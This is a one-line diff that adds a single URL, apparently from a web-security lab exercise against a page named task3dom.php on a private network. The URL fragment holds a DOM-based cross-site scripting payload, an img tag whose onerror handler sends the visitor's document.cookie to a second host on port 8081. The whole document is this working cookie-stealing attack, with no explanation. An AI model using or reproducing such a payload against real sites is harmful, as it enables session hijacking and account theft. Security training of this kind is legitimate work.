@@ -1,0 +1,1 @@
+http://192.168.1.203:80/task3dom.php#user=%3Cimg%20src=x%20onerror=%22new%20Image().src='http://192.168.1.201:8081/?c='+document.cookie;%22%3E
